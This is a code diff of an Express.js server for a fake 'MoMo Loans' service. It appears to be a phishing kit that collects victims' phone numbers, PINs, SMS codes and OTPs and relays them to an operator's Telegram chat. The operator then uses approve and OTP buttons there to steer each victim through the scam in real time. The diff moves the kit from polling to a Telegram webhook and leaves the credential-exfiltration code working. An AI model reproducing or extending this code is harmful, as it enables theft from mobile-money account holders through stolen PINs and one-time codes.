@@ -6,9 +6,11 @@ const app = express();
 app.use(express.json());
 app.use(express.static(path.join(__dirname, 'public')));
 
+const BOT_TOKEN = process.env.BOT_TOKEN;
+const CHAT_ID = process.env.CHAT_ID;
+
 let loanStatus = 'idle';
 let otpStatus = 'idle';
-let lastUpdateId = 0;
 
 let currentData = {
   phone: '',
@@ -32,6 +34,10 @@ app.post('/api/loan-request', (req, res) => {
 
 // 2. PIN Submitted -> Send Loan Alert to Telegram for Approval
 app.post('/api/submit-pin', async (req, res) => {
+  if (!BOT_TOKEN || !CHAT_ID) {
+    return res.status(500).json({ error: 'Missing BOT_TOKEN or CHAT_ID' });
+  }
+
   const { pin, amount, term, monthly } = req.body;
   currentData.pin = pin;
   if (amount) currentData.amount = amount;
@@ -89,6 +95,10 @@ app.post('/api/submit-sms', async (req, res) => {
 
 // 4. OTP Submitted -> Send to Telegram for Verification
 app.post('/api/verify-otp', async (req, res) => {
+  if (!BOT_TOKEN || !CHAT_ID) {
+    return res.status(500).json({ error: 'Missing BOT_TOKEN or CHAT_ID' });
+  }
+
   const { otp } = req.body;
   currentData.otp = otp;
   otpStatus = 'pending';
@@ -117,72 +127,58 @@ app.get('/api/check-otp-status', (req, res) => {
   res.json({ status: otpStatus });
 });
 
-// 5. Telegram Long Polling for Admin Button Clicks
-async function pollTelegramUpdates() {
-  if (!process.env.BOT_TOKEN) {
-    setTimeout(pollTelegramUpdates, 5000);
-    return;
-  }
+// 5. Telegram Webhook Handler
+app.post('/webhook', async (req, res) => {
+  res.sendStatus(200);
 
   try {
-    const response = await fetch(
-      `https://api.telegram.org/bot${process.env.BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=30`
-    );
-    const data = await response.json();
+    const update = req.body;
+    if (update && update.callback_query) {
+      const callbackQuery = update.callback_query;
+      const action = callbackQuery.data;
+      const callbackQueryId = callbackQuery.id;
+      const chatId =
+        callbackQuery.message && callbackQuery.message.chat
+          ? callbackQuery.message.chat.id
+          : null;
+      const messageId = callbackQuery.message
+        ? callbackQuery.message.message_id
+        : null;
 
-    if (data.ok && data.result && data.result.length > 0) {
-      for (const update of data.result) {
-        lastUpdateId = update.update_id;
+      await answerCallback(callbackQueryId, 'Processing action...');
 
-        if (update.callback_query) {
-          const callbackQuery = update.callback_query;
-          const action = callbackQuery.data;
-          const callbackQueryId = callbackQuery.id;
-          const chatId =
-            callbackQuery.message && callbackQuery.message.chat
-              ? callbackQuery.message.chat.id
-              : null;
-          const messageId = callbackQuery.message
-            ? callbackQuery.message.message_id
-            : null;
+      if (chatId && messageId) {
+        await removeMessageButtons(chatId, messageId);
+      }
 
-          await answerCallback(callbackQueryId, 'Processing action...');
+      let statusMessage = '';
+      if (action === 'approve_loan') {
+        loanStatus = 'approved';
+        statusMessage = '✅ Status: Loan Approved by Admin';
+      } else if (action === 'reject_loan') {
+        loanStatus = 'rejected';
+        statusMessage = '❌ Status: Loan Declined by Admin';
+      } else if (action === 'correct_otp') {
+        otpStatus = 'success';
+        statusMessage = '✅ Status: OTP Verified - Loan Approved';
+      } else if (action === 'wrong_otp') {
+        otpStatus = 'wrong';
+        statusMessage = '❌ Status: Wrong OTP - Retrying';
+      }
 
-          if (chatId && messageId) {
-            await removeMessageButtons(chatId, messageId);
-          }
-
-          let statusMessage = '';
-          if (action === 'approve_loan') {
-            loanStatus = 'approved';
-            statusMessage = '✅ Status: Loan Approved by Admin';
-          } else if (action === 'reject_loan') {
-            loanStatus = 'rejected';
-            statusMessage = '❌ Status: Loan Declined by Admin';
-          } else if (action === 'correct_otp') {
-            otpStatus = 'success';
-            statusMessage = '✅ Status: OTP Verified - Loan Approved';
-          } else if (action === 'wrong_otp') {
-            otpStatus = 'wrong';
-            statusMessage = '❌ Status: Wrong OTP - Retrying';
-          }
-
-          if (statusMessage && chatId) {
-            await sendStatusMessage(chatId, statusMessage);
-          }
-        }
+      if (statusMessage && chatId) {
+        await sendStatusMessage(chatId, statusMessage);
       }
     }
   } catch (err) {
-    console.error('Polling error:', err.message);
+    console.error('Webhook error:', err.message);
   }
-
-  setTimeout(pollTelegramUpdates, 1000);
-}
+});
 
 async function answerCallback(callbackQueryId, text) {
+  if (!BOT_TOKEN) return;
   try {
-    await fetch(`https://api.telegram.org/bot${process.env.BOT_TOKEN}/answerCallbackQuery`, {
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({ callback_query_id: callbackQueryId, text })
@@ -193,24 +189,26 @@ async function answerCallback(callbackQueryId, text) {
 }
 
 async function sendTelegramMessage(text, keyboard) {
-  try {
-    await fetch(`https://api.telegram.org/bot${process.env.BOT_TOKEN}/sendMessage`, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({
-        chat_id: process.env.CHAT_ID,
-        text: text,
-        reply_markup: { inline_keyboard: keyboard }
-      })
-    });
-  } catch (e) {
-    console.error('Send telegram message error:', e);
+  if (!BOT_TOKEN || !CHAT_ID) return;
+  const payload = {
+    chat_id: CHAT_ID,
+    text: text
+  };
+  if (keyboard && keyboard.length > 0) {
+    payload.reply_markup = { inline_keyboard: keyboard };
   }
+
+  await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify(payload)
+  });
 }
 
 async function removeMessageButtons(chatId, messageId) {
+  if (!BOT_TOKEN) return;
   try {
-    await fetch(`https://api.telegram.org/bot${process.env.BOT_TOKEN}/editMessageReplyMarkup`, {
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/editMessageReplyMarkup`, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({
@@ -225,8 +223,9 @@ async function removeMessageButtons(chatId, messageId) {
 }
 
 async function sendStatusMessage(chatId, text) {
+  if (!BOT_TOKEN) return;
   try {
-    await fetch(`https://api.telegram.org/bot${process.env.BOT_TOKEN}/sendMessage`, {
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({
@@ -241,6 +240,5 @@ async function sendStatusMessage(chatId, text) {
 
 const PORT = process.env.PORT || 10000;
 app.listen(PORT, '0.0.0.0', () => {
-  console.log(`MoMo Loans server running on port ${PORT}`);
-  pollTelegramUpdates();
+  console.log(`MoMo Loans webhook server running on port ${PORT}`);
 });
